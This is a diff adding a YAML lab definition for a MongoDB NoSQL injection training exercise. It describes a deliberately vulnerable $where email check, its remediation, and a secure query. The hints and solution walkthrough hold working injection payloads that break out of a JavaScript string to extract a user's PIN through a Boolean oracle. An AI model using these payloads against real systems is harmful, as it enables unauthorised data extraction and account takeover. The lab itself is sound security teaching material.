@@ -1,0 +1,78 @@
+# BOOL-02: Is this email taken? Lab data for the NoSQLi Range academy.
+id: BOOL-02
+order: 8
+title: Is this email taken?
+category: boolean
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-95]
+summary: The registration form's email check builds server-side JavaScript ($where) from what you type.
+scenario: >-
+  While you type an email address on the registration page, NexaMart2 asks whether it is already taken. The check
+  dates from the first platform, when email addresses were stored in mixed case. Mara Quinn, shift lead at the
+  Downtown Flagship store, opens the store till with her name (mara.quinn) and a six-digit PIN.
+objective: Open the store till (/store/pos) as mara.quinn.
+application:
+  feature: Registration email availability check
+  route: GET /api/account/email-available
+  vulnerable_parameter: email (query string)
+  other_parameters: []
+  query_context: JavaScript string literal inside $where
+  start: /account/register
+query:
+  vulnerable: |-
+    db.users.findOne({ $where: "this.email.toLowerCase() == 'x' || (this.username == 'mara.quinn' && '01234'.indexOf(this.pos.pin.charAt(0)) >= 0) || 'a' == 'b'.toLowerCase()" })
+  secure: |-
+    db.users.countDocuments({ emailLower: { $eq: "<email>" } }, { limit: 1 })
+learning_objectives:
+  - Break out of a JavaScript string in $where and use it as a Boolean oracle over other fields.
+  - Know that $where, $function and $accumulator are deprecated in MongoDB 8.0 but still run.
+prerequisites:
+  - BOOL-01; basic JavaScript.
+accounts:
+  - {username: (none), password: (none), role: Guest visitor}
+  - {username: mara.quinn, password: PIN random per reset, role: Target till account}
+completion:
+  rule: session_created
+  condition: A till (POS) session for mara.quinn was created with her PIN.
+  evidence: The validator finds a session for mara.quinn created via pos-pin in this instance.
+reset:
+  procedure: Rebuilds nm2_lab_bool02 with a new PIN for mara.quinn. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/account.js (region NM2:BOOL-02 secure, emailTaken)
+  summary: The value must be an email address; it is compared with $eq on a lower-cased, uniquely indexed field. No server-side JavaScript.
+code:
+  region: NM2:BOOL-02
+  vulnerable: services/shop/src/vulnerable/bool02-email-available.js
+  secure: services/shop/src/features/account.js
+source_to_sink:
+  - "Source: email in the query string of GET /api/account/email-available."
+  - "Sink: the value is pasted into the JavaScript of a $where clause that the server evaluates for every user document."
+  - "Observed: {\"available\": false} when the expression was true for some document, {\"available\": true} otherwise."
+root_cause: >-
+  Input is concatenated into JavaScript that MongoDB evaluates per document, so you can ask any question about any
+  user's fields. A second weakness: till PINs are stored in plain text.
+remediation:
+  - Never build $where, $function or $accumulator code from input; store a normalised field (emailLower) and query it with $eq.
+  - Disable server-side JavaScript in production (security.javascriptEnabled false).
+  - Store PINs hashed and rate-limit both endpoints.
+hints:
+  - Type a quote into the email field. Does the answer change, or break?
+  - The comparison is JavaScript. Close the string, add || (…), and reopen a string so the rest still parses.
+  - 'Guard property access (this.username == ''mara.quinn'' && …): documents without pos throw an error.'
+solution:
+  walkthrough:
+    - text: 'Probe the oracle with a true and a false condition:'
+      code: GET /api/account/email-available?email=x' || (this.username == 'mara.quinn' && true) || 'a' == 'b
+    - text: 'It answers {"available": false} for true and {"available": true} for false. Now ask about each digit of the PIN, for example by halves:'
+      code: x' || (this.username == 'mara.quinn' && '01234'.indexOf(this.pos.pin.charAt(0)) >= 0) || 'a' == 'b
+    - text: Six digits take about 24 requests. Then sign in at /store/pos as mara.quinn with the PIN. Guessing is not an option there (five wrong PINs lock the till). The lab is solved.
+database_notes: >-
+  $where runs JavaScript for every candidate document; `this` is the document. MongoDB 8.0 logs "$where is deprecated"
+  but still executes it. Inside $where there is no `db` object, so you can only read the fields of the documents being
+  scanned.
+regression_test: tests/e2e/test_labs.py::test_exploit[BOOL-02-vulnerable]
